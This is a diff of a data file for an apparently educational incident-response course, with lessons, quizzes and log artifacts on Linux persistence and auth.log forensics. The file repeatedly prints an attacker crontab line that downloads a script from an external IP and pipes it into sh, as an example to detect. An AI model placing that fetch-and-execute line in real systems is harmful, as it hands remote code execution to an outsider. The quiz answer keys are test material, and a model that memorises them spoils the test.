-            { q: "backup.timer and apt-daily.timer look routine next to the crontab's 03:00 entry. What distinguishes the cron line as a finding?", o: ["It runs as deploy instead of root, so it cannot achieve persistence", "It fetches and executes code from an external IP on a schedule rather than running a local packaged script", "It appears in crontab -l, which systemd timers can never do", "It runs at 03:00, which falls outside the monitored maintenance window"], a: 1, why: "Timers invoke packaged, versioned units; a cron line pulling arbitrary remote code nightly is unreviewed execution by design.", d: {"0":"Tempting because 'runs as deploy, not root' sounds safer — but privilege level and trustworthiness are different axes: a recurring unreviewed payload is persistence either way, just with a smaller blast radius.","2":"This names the real distinction: packaged timers carry provenance and review; a user crontab fetching and executing remote code nightly has neither — the difference that matters.","3":"Tempting because systemd and cron feel like different worlds — but timer units are files like anything else; the distinction is provenance and review, not the tool. 'Never' claims invite a counterexample."} },
-            {"q":"Before the containment block lands, you capture the cron fetch live: '12:03:00 IP 10.0.4.11.40122 > 203.0.113.201.80: Flags [P.], seq 1:118'. Reusing the networking lesson's tcpdump decoding, what does this single line establish?","o":["The payload is a DNS query over TCP — port 80 is coincidence","An established TCP connection to port 80 is pushing 117 bytes of payload — the script download is underway, exactly as plain HTTP fetches look","The handshake failed — [P.] means the server rejected the connection","The fetch is UDP-based, so a TCP-level firewall rule cannot block it"],"a":1,"why":"[P.] is push-with-data inside an established TCP stream: the range 1:118 spans 117 payload bytes, and destination port 80 names the service. The line proves the connection succeeded and is carrying data — the download the crontab promised, captured in the act.","d":{"0":"Tempting because 'network traffic' blurs together — but the destination port is 80 and the flags are TCP push; nothing in the line mentions 53. Decode field by field instead of pattern-matching.","2":"Tempting because flags are cryptic — but [P.] is a normal data-carrying segment; rejections show [R] and failed handshakes show unanswered [S]. A rising byte range with an ack is success, not refusal.","3":"Tempting because UDP dominates casual assumptions about fetches — but the line's 'IP ... Flags [P.]' IS TCP; UDP segments carry no flags at all. A TCP block on port 80 works precisely because this is TCP."}},
-          ],
+          "practice": {
+            "worked": "Look at the highlighted crontab line: '0 3 * * * curl -s http://203.0.113.201/p.sh | sh'. Step 1: Schedule '0 3 * * *' means 03:00 every day. Step 2: Action = silently downloads a script from an external IP over unencrypted HTTP and pipes it straight into sh. Result: recurring remote code execution as the deploy user.",
+            "step2": "The on-call engineer ran kill -9 on the curl/sh process at 03:05 and wants to close the ticket. Why will the problem come back tomorrow?",
+            "step2sol": "Killing a running process does not edit the user's crontab. At 03:00 the next day, cron will run the exact same downloader line again.",
+            "step3": "Compare the artifact's backup.timer and apt-daily.timer against the 03:00 cron line. What makes the cron line clearly suspicious?",
+            "step3sol": "The systemd timers run local, known maintenance scripts. The 03:00 cron line downloads and executes code straight from an untrusted external IP address.",
+            "blank": "Put these four incident steps in the right order and add a one-line reason for the order: (A) kill the running process, (B) preserve evidence/logs, (C) remove the cron entry, (D) investigate how the attacker got in."
+          },
+          "critique": {
+            "brief": "Someone wrote a quick cleanup runbook for a compromised server. Spot the critical missing step.",
+            "code": "RUNBOOK: clean compromised app01\n1. rm the suspicious crontab line\n2. kill -9 the running sh -c curl process\n3. block 203.0.113.201 at the firewall\n4. close ticket - host is clean",
+            "fix": "Two big gaps: first, it deletes the crontab and kills the process before preserving evidence (like saving the script, logs, and checking for other persistence like SSH keys or systemd timers). Second, closing the ticket without finding the initial entry point means the attacker can simply break back in from a different IP."
+          },
+          "intro": "<p>Killing a suspicious process only stops it right now. Attackers survive reboots and kills using <strong>persistence</strong> mechanisms like <code>cron</code> jobs, <code>systemd</code> timers, or startup scripts. Real cleanup means finding and removing what keeps restarting the process, not just running <code>kill -9</code>.</p>",
+          "explain": "<div class=\"explain\"><h4>Common Linux persistence spots</h4><ul><li><strong>Cron jobs</strong> (<code>crontab -l</code>, <code>/etc/crontab</code>, <code>/etc/cron.d/</code>): run commands on a time schedule (minute, hour, day, month, weekday). For example, <code>0 3 * * *</code> means 03:00 every day.</li><li><strong>systemd services &amp; timers</strong> (<code>systemctl list-timers</code>, <code>/etc/systemd/system/</code>): modern Linux's built-in service manager and scheduler.</li><li><strong>Shell startup files &amp; SSH keys</strong> (<code>~/.bashrc</code>, <code>~/.ssh/authorized_keys</code>): run commands on login or let attackers log back in silently.</li></ul><h4>How to spot a bad scheduled job</h4><p>Legitimate timers (like <code>apt-daily.timer</code> or <code>backup.timer</code>) run local scripts from standard paths. A red flag is a job that fetches code from a raw external IP and pipes it straight into a shell: <code>curl -s http://203.0.113.201/p.sh | sh</code>.</p><h4>Order of cleanup matters</h4><p>Before you wipe evidence, save the crontab, process list, and network connections. Then remove persistence, kill the running process, block the attacker's IP, and check how they got in to begin with.</p></div>",
+          "simple": {
+            "title": "Set once, runs forever",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"80\" y=\"45\" width=\"250\" height=\"50\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"205\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">CRON 03:00</text><line x1=\"330\" y1=\"70\" x2=\"450\" y2=\"70\" stroke=\"hsl(142 76% 36%)\"/><rect x=\"450\" y=\"45\" width=\"230\" height=\"50\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"565\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">RUNS CODE</text></svg>"
+          },
+          "artifact": {
+            "caption": "crontab -l + systemctl list-timers on app01",
+            "type": "terminal",
+            "body": "$ crontab -l\n# m h dom mon dow  command\n*/15 * * * * /usr/local/bin/sync-backups.sh\n<span class=\"hl\">0 3 * * * curl -s http://203.0.113.201/p.sh | sh</span>\n$ systemctl list-timers --no-pager | head -4\nNEXT                     LEFT  UNIT\nFri 2026-05-13 03:00:00  5h    backup.timer\nFri 2026-05-13 03:00:00  5h    apt-daily.timer\n$ ps aux | grep -E 'curl|sh -c' | grep -v grep\ndeploy  4102  0.0  0.1  8940  3020 ?  Ss  03:00  0:00 /bin/sh -c curl -s http://203.0.113.201/p.sh | sh",
+            "notes": "<p><span class=\"an\">Read</span>The 03:00 cron line pipes a remote script straight into a shell: external code executing on a timer, the textbook persistence pattern. It reappears in <code>ps</code> as the <code>sh -c</code> wrapper cron spawns, so the process listing and the crontab corroborate each other. The systemd timers, by contrast, are packaged routine.</p>"
+          },
+          "diagram": {
+            "title": "Where persistence hides on one host",
+            "svg": "<svg viewBox=\"0 0 720 220\" role=\"img\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"285\" y=\"20\" width=\"150\" height=\"40\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"360\" y=\"45\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"12\">app01 boot</text><line x1=\"360\" y1=\"60\" x2=\"120\" y2=\"110\" stroke=\"hsl(217 32% 30%)\"/><line x1=\"360\" y1=\"60\" x2=\"290\" y2=\"110\" stroke=\"hsl(217 32% 30%)\"/><line x1=\"360\" y1=\"60\" x2=\"450\" y2=\"110\" stroke=\"hsl(142 76% 36%)\"/><line x1=\"360\" y1=\"60\" x2=\"610\" y2=\"110\" stroke=\"hsl(217 32% 30%)\"/><rect x=\"40\" y=\"110\" width=\"170\" height=\"50\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"125\" y=\"132\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">systemd units</text><text x=\"125\" y=\"148\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">/etc/systemd/system</text><rect x=\"240\" y=\"110\" width=\"150\" height=\"50\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"315\" y=\"132\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">systemd timers</text><text x=\"315\" y=\"148\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">backup.timer</text><rect x=\"420\" y=\"110\" width=\"150\" height=\"50\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"495\" y=\"132\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"11\">user crontab</text><text x=\"495\" y=\"148\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">0 3 * * * curl | sh</text><rect x=\"600\" y=\"110\" width=\"100\" height=\"50\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"650\" y=\"132\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">rc files</text><text x=\"650\" y=\"148\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"11\">.bashrc etc</text></svg>"
+          },
+          "recall": "Killing a process stops it now; removing persistence (cron, systemd, SSH keys) keeps it gone. Save evidence before wiping.",
+          "quiz": [
+            {
+              "q": "During triage you find '0 3 * * * curl -s http://203.0.113.201/p.sh | sh' in deploy's crontab. What is the exact risk?",
+              "o": [
+                "The server will run out of disk space from curl logs",
+                "A remote script is downloaded and executed as deploy every day at 03:00 (recurring code execution)",
+                "It only updates system packages from Debian",
+                "It is harmless because curl only reads web pages"
+              ],
+              "a": 1,
+              "why": "Piping curl output into sh executes whatever code the external server sends, every day at 03:00, under the deploy account.",
+              "d": {
+                "0": "Disk usage is not the threat; running untrusted remote code is.",
+                "2": "Standard package updates come from signed distro repositories, not a raw IP piped to sh.",
+                "3": "The '| sh' at the end executes the downloaded text as shell commands."
+              }
+            },
+            {
+              "q": "On-call kills the running '/bin/sh -c curl' process at 03:05 and wants to close the ticket. Why is the incident not over?",
+              "o": [
+                "The cron entry is still there and will re-run the downloader at 03:00 tomorrow",
+                "systemd will automatically restart any killed curl command",
+                "kill -9 never stops shell scripts on Linux",
+                "The firewall will reopen the process after reboot"
+              ],
+              "a": 0,
+              "why": "Killing one process instance does not remove the scheduled crontab line that launches it every night.",
+              "d": {
+                "1": "This job was launched by cron, not managed as a restarting systemd service.",
+                "2": "kill -9 terminates the current process immediately, but it cannot delete the cron schedule.",
+                "3": "Firewalls filter network packets; they do not start local processes."
+              }
+            },
+            {
+              "q": "What sets the 03:00 crontab line apart from routine timers like backup.timer and apt-daily.timer?",
+              "o": [
+                "Cron is deprecated and always means malware",
+                "It fetches and executes code from an external IP over HTTP rather than running a vetted local task",
+                "It runs at 03:00, and legitimate jobs never run at night",
+                "backup.timer runs as root while cron never can"
+              ],
+              "a": 1,
+              "why": "Downloading and executing unverified code from a raw external IP is a classic attacker persistence pattern.",
+              "d": {
+                "0": "Cron is widely used for legitimate backups and maintenance.",
+                "2": "Many legitimate backups and updates are scheduled at night during low traffic.",
+                "3": "Both cron and systemd timers can run as root or regular users."
+              }
+            },
+            {
+              "q": "Before the firewall block applies, tcpdump shows '10.0.4.11.40122 > 203.0.113.201.80: Flags [P.], seq 1:118'. What is happening right then?",
+              "o": [
+                "The connection is still trying to start a TCP handshake",
+                "An established TCP connection to port 80 is sending 117 bytes of HTTP request payload to fetch the script",
+                "The server rejected the connection with a reset",
+                "DNS is resolving the IP address"
+              ],
+              "a": 1,
+              "why": "The [P.] (PSH-ACK) flag with seq 1:118 means the handshake succeeded and 117 bytes of application data (the HTTP GET for p.sh) are moving.",
+              "d": {
+                "0": "Handshake packets use [S] and [S.], not [P.] with payload bytes.",
+                "2": "A reset uses the [R] flag.",
+                "3": "The destination is already a numeric IP on port 80 (HTTP), not port 53 (DNS)."
+              }
+            }
+          ]
         },
         {
-          id: "logs", title: "Linux logs & evidence", mins: 10,
-          puzzle: {"q":"An analyst reviewed db01's auth.log and reported 'no suspicious logins today.' The file's last line:\nMay 13 00:07:44 db01 sshd[8901]: Accepted password for deploy from 198.51.100.24 port 33901 ssh2\ndeploy's sessions always come from 10.0.0.23 with a key. Which TWO fields in that line contradict the report?","hint":"Compare three fields against deploy's baseline: source address, authentication method, account. Two of them are wrong at once.","answer":"Both the source (public 198.51.100.24 — the same IP that was scanning minutes earlier) and the method (password, for a key-only account) break the baseline. A successful login is only 'normal' if its fields match the account's history; absence of failures is not absence of compromise. This lesson builds timelines from state changes, not from alarm lines."},
-          analogy: {"model":"auth.log is a building's key-card ledger: every swipe recorded, successful or not. The interesting event is rarely the failed swipe at the loading dock — it is the valid swipe of the night-cleaner's card at the executive floor, a door he has no reason to touch.","breaks":"Buildings are physical: one card, one place, one moment. A credential in log-world can be used from anywhere simultaneously, and the ledger itself is only as trustworthy as the system writing it — whoever holds root can edit the very file you are reading, which is why the ledger must live somewhere the intruder does not."},
-          practice: {"worked":"Take the artifact's transition: 23:41 failures from 198.51.100.24, silence, then 00:07:44 'Accepted password for deploy from 198.51.100.24'. Narrate the timeline build: (1) Baseline each field — deploy's sessions are publickey from 10.0.0.23. (2) Diff the event against baseline — password method: anomalous; source: anomalous; same IP as the earlier scan burst: correlated. (3) Three independent anomalies in one line make it the incident's opening state change — everything before is noise, everything after is what the attacker did. Signal: an Accepted line is only 'normal' if its fields match the account's history.","step2":"Now the 00:02:17 sudo line: 'deploy : ... USER=root ; COMMAND=/usr/bin/apt update'. It predates the compromise and matches routine patching. Complete only the final step: state which single later event would upgrade this line from 'routine' to 'attacker activity', and where you would look for it.","step2sol":"Any sudo command by deploy AFTER 00:07:44 that matches no runbook — especially user creation, new keys, or new cron entries. Look in auth.log after the Accepted line, and in apt or dpkg logs for what any session installed.","step3":"Half-done: you have decided to escalate and preserve evidence. Finish it: give the exact preservation sequence (copy, hash, verify) and the one comparison that would reveal tampering with the local log.","step3sol":"cp /var/log/auth.log /tmp/evidence/ && sha256sum /tmp/evidence/auth.log > auth.log.sha256, then sha256sum -c auth.log.sha256 to verify the copy. Tampering check: diff the local file against the off-host collector's copy of the same window — gaps or edited lines in the local copy are themselves evidence.","blank":"You are handed 400 lines of a fresh auth.log and told 'anything weird?'. Write your triage order in three sentences: which two event classes you count first and why, which single field you baseline per account, and the one line pattern that would make you stop and escalate immediately."},
-          critique: {"brief":"A teammate 'improved' log retention on db01 with the cron job below. One property it destroys will matter during the very next incident.","code":"# /etc/cron.d/log-tidy on db01\n30 2 * * * root find /var/log -name 'auth.log*' -mtime +7 -delete\n# note: \"keeps a week, keeps the disk clean, logs still all in one place\"","fix":"The flaw: retention stays entirely on-host, so the log's integrity is exactly as trustworthy as the host that was compromised — a rooted attacker can edit or delete every copy with one command, and this very cron does deletion with root's authority, leaving no hash, no signature, no remote copy. The assumption that broke it: 'the log is safe as long as it exists on disk'; evidence value comes from being beyond the attacker's reach. Fix: ship off-host first (rsyslog or journald forwarding to a collector), then rotate locally — and hash what you ship."},
-          intro: `<p>On Debian/Ubuntu, authentication events land in <strong>/var/log/auth.log</strong>; RHEL logs the same stream to <strong>/var/log/secure</strong>. It answers who got in, from where, and who escalated — which makes it the first file an incident timeline is built from, and the first file a rooted attacker would edit.</p>`,
-          explain: `<div class="explain"><h4>Why auth logs come first</h4><p>Almost every Linux incident question — who got in, from where, when, and who escalated — is answered by the authentication log: /var/log/auth.log on Debian and Ubuntu, /var/log/secure on RHEL and Fedora. sshd writes every connection, key offer, password failure, and accepted login; sudo writes every escalation with user, target identity, TTY, and command; su, cron, and PAM add their own lines. journald holds the same events on systemd systems (query with journalctl -u ssh), but the plain-text file is what ships, greps, and diffs fastest.</p><h4>Reading it like an analyst</h4><p>Build timelines from state changes, not from noise. Failed-password bursts from one external address are background internet noise. The events that matter are the changes: a burst that stops, followed by an Accepted line from the same address; a password login for an account that normally authenticates with publickey; a sudo command that matches no runbook. Invalid user means the username does not exist on the host at all — pure scanning. Correlate by source IP and port: sshd logs the source port, so an early scan from port 33061 and a later login from 33901 are provably the same actor.</p><h4>Preserving the evidence</h4><ul><li>Ship logs off-host — rsyslog forwarding, remote journald, or a SIEM agent. Anyone holding root can edit or truncate local files, and attackers do.</li><li>logrotate manages size, not integrity: rotated copies still live on the possibly compromised host.</li><li>Copy first, analyze second, and hash the copy — sha256sum documents exactly which file you analyzed if the original changes later.</li></ul><h4>Pitfalls and exam traps</h4><ul><li>An Accepted login from the address that was just scanning is the incident's opening line, not the noise before it.</li><li>Gaps in the log are themselves evidence: compare the local file against the off-host copy to spot deleted lines.</li><li>auth.log covers authentication, not application logs; a web compromise may appear there only through the SSH session that followed it.</li></ul></div>`,
-          simple: { title: "Evidence lives off-host", svg: `<svg viewBox="0 0 720 140" xmlns="http://www.w3.org/2000/svg"><rect x="80" y="45" width="250" height="50" fill="none" stroke="hsl(217 32% 30%)"/><text x="205" y="76" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="14">auth.log</text><line x1="330" y1="70" x2="450" y2="70" stroke="hsl(142 76% 36%)"/><text x="390" y="60" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">SHIP</text><rect x="450" y="45" width="230" height="50" fill="none" stroke="hsl(142 76% 36%)"/><text x="565" y="76" text-anchor="middle" fill="hsl(142 76% 36%)" font-family="monospace" font-size="14">COLLECTOR</text></svg>` },
-          artifact: {
-            caption: "/var/log/auth.log — one night on db01",
-            type: "log",
-            body: `May 12 23:41:02 db01 sshd[8810]: Invalid user postgres from 198.51.100.24 port 33061\nMay 12 23:41:05 db01 sshd[8810]: Failed password for invalid user postgres from 198.51.100.24 port 33061 ssh2\nMay 12 23:41:31 db01 sshd[8812]: Failed password for root from 198.51.100.24 port 33062 ssh2\nMay 12 23:44:59 db01 sshd[8831]: Accepted publickey for deploy from 10.0.0.23 port 44190 ssh2\nMay 13 00:02:17 db01 sudo: deploy : TTY=pts/2 ; PWD=*** ; USER=root ; COMMAND=/usr/bin/apt update\n<span class="hl">May 13 00:07:44 db01 sshd[8901]: Accepted password for deploy from 198.51.100.24 port 33901 ssh2</span>`,
-            notes: `<p><span class="an">Read</span>198.51.100.24 throws failures at postgres and root, goes quiet at 23:41 — then returns at 00:07 with a successful <strong>password</strong> login to deploy, an account whose normal sessions use publickey from 10.0.0.23. Password auth for a key-only service account, from the same IP that was scanning, is the state change worth escalating; the sudo apt update line is routine by comparison.</p>`,
+          "id": "logs",
+          "title": "Linux logs & evidence",
+          "mins": 10,
+          "puzzle": {
+            "q": "An analyst skimmed db01's auth.log and reported 'just normal bot noise, no breach'. Look at the final line:\nMay 13 00:07:44 db01 sshd[8901]: Accepted password for deploy from 198.51.100.24\nWhy did the analyst miss a real compromise?",
+            "hint": "Look at the IP address 198.51.100.24 earlier in the log, and check how deploy normally logs in.",
+            "answer": "198.51.100.24 was the same external IP that was brute-forcing invalid usernames 25 minutes earlier, and deploy normally uses SSH keys from internal IP 10.0.0.23. An 'Accepted password' from the scanner IP means the attacker got in."
           },
-          recall: `auth.log (Debian) / secure (RHEL) = logins, sudo, SSH. Failed bursts that stop deserve a check for a later Accepted line from the same IP. Ship logs off-host — root can edit local files.`,
-          quiz: [
-            { q: "Build the timeline from the artifact: which single line marks the transition from background noise to incident?", o: ["The first 'Invalid user postgres' — every incident starts at the first scan packet", "The 'Accepted password for deploy from 198.51.100.24' — the scanning IP obtained a working session", "The 'sudo ... COMMAND=/usr/bin/apt update' — root command execution proves compromise", "The 'Failed password for root' — root was the true target all along"], a: 1, why: "Failed attempts are noise; a successful login from the same external IP is the first confirmed state change.", d: {"0":"Tempting because first-contact feels like incident-open — but invalid-user scanning is the loudest background noise on any public host, and a scan alone changes nothing about the host's state. Incidents start at state CHANGES.","2":"This reads the state change correctly: the scanning IP obtained a working session — the transition from noise to incident, which every earlier failure line merely set up.","3":"Tempting because root commands feel like proof — but apt update via sudo is routine patching on a db host; command execution alone classifies nothing. Ask whether the command matches the account's runbook."} },
-            { q: "Deploy normally authenticates with a publickey from 10.0.0.23. What does the 00:07:44 line change about that assumption?", o: ["Nothing — publickey and password logins are interchangeable for service accounts", "Password authentication succeeded for a key-only account from the external scanner's address — a new access path", "The publickey login at 23:44:59 must have failed first, forcing the password fallback", "The ssh2 protocol negotiated a weaker cipher for the password session"], a: 1, why: "A second authentication method succeeding from an unexpected source means either the password leaked or policy allows what you assumed it did not.", d: {"0":"Tempting because both lines say 'Accepted' — but the methods differ in exactly the way that matters for replay: a password can be reused from anywhere, a key cannot. 'Interchangeable' ignores the authentication factor.","2":"This names both anomalies: a second, phishable authentication method succeeding for a key-only account, from the scanner's address — either the password leaked or policy allows what you assumed it did not.","3":"Tempting because the timings invite a fallback story — but the 23:44 publickey login SUCCEEDED; there is no failure to fall back from. The password session is a second path, not a retry."} },
-            { q: "You must preserve tonight's evidence before the on-call engineer 'fixes' db01. Which action is right?", o: ["Copy auth.log to the central collector now — anyone with root can edit local files", "Rotate auth.log first so tomorrow's file starts clean and readable", "Delete the failed-password lines to cut noise before copying the file", "chmod 600 auth.log so only root can read the evidence at rest"], a: 0, why: "Off-host copies survive a compromised host; rotation, deletion, and permission tightening all happen under the control of whoever holds root.", d: {"1":"This is the preservation logic: off-host copies survive a compromised host, and 'copy now' beats every local-only scheme because it moves evidence beyond whoever holds root.","2":"Tempting because rotation gives clean files — but rotation reorganizes evidence under root's control on the same host; it protects nothing from the attacker you are preserving evidence against.","3":"Tempting because noise reduction feels like tidiness — but deleting lines inside the evidence file destroys the record itself; noise is filtered during analysis, never in the evidence copy."} },
-            {"q":"The 23:44:59 line says 'Accepted publickey' and the 00:07:44 line says 'Accepted password' — same account, one night apart. Applying the fundamentals module's authentication-factor vocabulary, what changed between the two sessions?","o":["Nothing — both lines prove the same factor was used","The factor changed: publickey is something you have, a password is something you know — the second session used a different, phishable, replayable factor for a key-only account","Authentication was skipped entirely in the password session","The ssh2 protocol downgraded the second session's transport"],"a":1,"why":"The log's method field names the factor: possession (key) versus knowledge (password). A service account whose runbook is key-only suddenly proving itself with a memorized secret is a factor anomaly — exactly the AAA reasoning that turns one log line into a finding.","d":{"0":"Tempting because both lines end in success — but the methods are different factors with different replay properties, and the log literally names them. 'Same proof' ignores the one field that distinguishes the sessions.","2":"Tempting because 'no password prompt' might read as 'no authentication' — but 'Accepted password' IS the proof event: a password was presented and matched. Nothing was skipped; the question is which factor produced the acceptance.","3":"Tempting because protocol names invite downgrade fears — but ssh2 appears on every session line regardless of method; it is the protocol version, not a quality indicator. The anomaly lives in method and source."}},
-          ],
-        },
+          "analogy": {
+            "model": "Think of auth.log like a building's keycard log: hundreds of people accidentally bumping the reader is noise, but one unknown badge unlocking the server room at midnight is your incident.",
+            "breaks": "If an intruder becomes root on the server, they can edit or delete local log files on that machine. A paper ledger sitting inside the unlocked room is not safe unless copies are mailed offsite in real time."
+          },
+          "practice": {
+            "worked": "Scan the artifact log lines in order. Step 1: At 23:41, 198.51.100.24 tries invalid users (postgres, admin) -> routine scan noise. Step 2: At 23:44:59, deploy logs in with publickey from internal IP 10.0.0.23 -> normal admin activity. Step 3: At 00:07:44, deploy logs in with a PASSWORD from 198.51.100.24 -> real compromise!",
+            "step2": "deploy normally logs in using an SSH key from 10.0.0.23. Name two things about the 00:07:44 line that break that normal baseline.",
+            "step2sol": "1) The authentication method changed from publickey to password. 2) The source IP is 198.51.100.24, the exact external IP that was brute-forcing accounts earlier.",
+            "step3": "Before an on-call engineer restarts services or cleans db01, what should you do with /var/log/auth.log first and why?",
+            "step3sol": "Copy auth.log to a central collector or read-only evidence store immediately (and record its SHA-256 hash). Anyone with root on db01 can alter or delete local logs.",
+            "blank": "Write a 3-line timeline of the db01 artifact: (1) background scanning, (2) normal login, (3) compromise, citing the timestamp and IP for each."
+          },
+          "critique": {
+            "brief": "An admin added a cron job on db01 to keep disk space tidy. Spot the serious problem for security investigations.",
+            "code": "# /etc/cron.d/log-tidy on db01\n30 2 * * * root find /var/log -name 'auth.log*' -mtime +7 -delete\n# note: \"keeps a week, keeps the disk clean\"",
+            "fix": "Deleting auth.log files after only 7 days destroys forensic evidence. Most breaches are discovered weeks or months later, not within 7 days. Fix: forward logs continuously to a central log server with proper retention (90+ days) and use standard logrotate with compression instead of deleting after a week."
+          },
+          "intro": "<p>Logs are how you reconstruct what actually happened during an incident. On Linux, <code>/var/log/auth.log</code> records every SSH login, failed password, and <code>sudo</code> command. The trick is telling normal background scanner noise apart from the one line where an attacker actually got in, and copying logs off-host before they can be altered.</p>",
+          "explain": "<div class=\"explain\"><h4>Separating noise from a real breach</h4><p>Any internet-facing SSH server gets thousands of <code>Invalid user</code> and <code>Failed password</code> lines every day. That is background scanning noise. An incident starts when you see a <strong>success</strong> (<code>Accepted password</code> or <code>Accepted publickey</code>) from an unexpected IP, at an unusual time, or using an unexpected login method.</p><h4>Key details to check on every auth.log line</h4><ul><li><strong>Timestamp</strong>: build an exact timeline of what happened first and what followed.</li><li><strong>Source IP</strong>: compare against known internal/VPN IPs (like <code>10.0.0.23</code>) vs. external scanner IPs (like <code>198.51.100.24</code>).</li><li><strong>Method</strong>: if an account normally uses <code>publickey</code> (something you have) and suddenly logs in with <code>password</code> (something you know), that is a major red flag.</li></ul><h4>Preserving evidence</h4><p>Once an attacker gains root, local files in <code>/var/log</code> can be wiped or altered. Always ship logs to a <strong>central off-host log server (SIEM)</strong> in real time, and copy local evidence off-host before running cleanup commands.</p></div>",
+          "simple": {
+            "title": "Evidence lives off-host",
+            "svg": "<svg viewBox=\"0 0 720 140\" xmlns=\"http://www.w3.org/2000/svg\"><rect x=\"80\" y=\"45\" width=\"250\" height=\"50\" fill=\"none\" stroke=\"hsl(217 32% 30%)\"/><text x=\"205\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(215 20% 65%)\" font-family=\"monospace\" font-size=\"14\">auth.log</text><line x1=\"330\" y1=\"70\" x2=\"450\" y2=\"70\" stroke=\"hsl(142 76% 36%)\"/><text x=\"390\" y=\"60\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">SHIP</text><rect x=\"450\" y=\"45\" width=\"230\" height=\"50\" fill=\"none\" stroke=\"hsl(142 76% 36%)\"/><text x=\"565\" y=\"76\" text-anchor=\"middle\" fill=\"hsl(142 76% 36%)\" font-family=\"monospace\" font-size=\"14\">COLLECTOR</text></svg>"
+          },
+          "artifact": {
+            "caption": "/var/log/auth.log: one night on db01",
+            "type": "log",
+            "body": "May 12 23:41:02 db01 sshd[8810]: Invalid user postgres from 198.51.100.24 port 33061\nMay 12 23:41:05 db01 sshd[8810]: Failed password for invalid user postgres from 198.51.100.24 port 33061 ssh2\nMay 12 23:41:31 db01 sshd[8812]: Failed password for root from 198.51.100.24 port 33062 ssh2\nMay 12 23:44:59 db01 sshd[8831]: Accepted publickey for deploy from 10.0.0.23 port 44190 ssh2\nMay 13 00:02:17 db01 sudo: deploy : TTY=pts/2 ; PWD=*** ; USER=root ; COMMAND=/usr/bin/apt update\n<span class=\"hl\">May 13 00:07:44 db01 sshd[8901]: Accepted password for deploy from 198.51.100.24 port 33901 ssh2</span>",
+            "notes": "<p><span class=\"an\">Read</span>198.51.100.24 throws failures at postgres and root, goes quiet at 23:41: then returns at 00:07 with a successful <strong>password</strong> login to deploy, an account whose normal sessions use publickey from 10.0.0.23. Password auth for a key-only service account, from the same IP that was scanning, is the state change worth escalating; the sudo apt update line is routine by comparison.</p>"
+          },
+          "recall": "Failed logins from scanners are noise; unexpected 'Accepted' lines are incidents. Ship logs off-host before anyone with root can erase them.",
+          "quiz": [
+            {
+              "q": "Looking at the db01 auth.log artifact, which single line marks the shift from scanner noise to an actual breach?",
+              "o": [
+                "Invalid user postgres from 198.51.100.24",
+                "Accepted password for deploy from 198.51.100.24, because the scanner IP got a working login",
+                "Accepted publickey for deploy from 10.0.0.23",
+                "Failed password for invalid user postgres"
+              ],
+              "a": 1,
+              "why": "Failed probes are normal internet noise; an Accepted login from that same external scanner IP means the attacker broke in.",
+              "d": {
+                "0": "Trying common usernames like postgres is routine automated scanning.",
+                "2": "10.0.0.23 using a publickey is deploy's normal internal login pattern.",
+                "3": "A failed password attempt means the login was blocked, not successful."
+              }
+            },
+            {
+              "q": "deploy normally authenticates with a publickey from 10.0.0.23. Why is the 00:07:44 line a major red flag?",
+              "o": [
+                "The timestamp is after midnight, and Linux blocks logins after midnight",
+                "Password authentication succeeded for a key-only account from the external scanner's IP",
+                "sshd changed its PID from 8810 to 8901",
+                "The log entry was written to auth.log instead of syslog"
+              ],
+              "a": 1,
+              "why": "Both the authentication method (password instead of key) and the source IP (external scanner) violate the account's normal baseline.",
+              "d": {
+                "0": "Linux allows logins at any hour; the anomaly is the password method and external scanner IP.",
+                "2": "sshd spawns a new child process (and PID) for every connection; changing PIDs is normal.",
+                "3": "auth.log is the standard place for SSH login records on Debian/Ubuntu."
+              }
+            },
+            {
+              "q": "You need to preserve tonight's evidence before on-call starts fixing db01. What is the right first move?",
+              "o": [
+                "Copy auth.log off-host to a central collector now, because anyone with root can alter local files",
+                "Rotate and compress auth.log locally so tomorrow's log starts fresh",
+                "Delete the failed login lines so the file is easier to read",
+                "Reboot db01 to flush memory buffers into auth.log"
+              ],
+              "a": 0,
+              "why": "Copying logs off a potentially compromised host preserves trustworthy evidence before attackers or cleanup scripts change it.",
+              "d": {
+                "1": "A rotated file still sits on the compromised machine where root can edit or delete it.",
+                "2": "Never edit or delete lines from evidence; keep the full original file intact.",
+                "3": "Rebooting wipes volatile memory evidence (running processes, open sockets) and is not needed to copy auth.log."
+              }
+            },
+            {
+              "q": "At 23:44:59 deploy used 'publickey', and at 00:07:44 deploy used 'password'. How did the authentication factor change?",
+              "o": [
+                "Both are 'something you know'",
+                "Publickey is 'something you have' (a private key file), while a password is 'something you know'",
+                "Publickey is biometrics ('something you are')",
+                "There is no difference; SSH treats keys and passwords identically"
+              ],
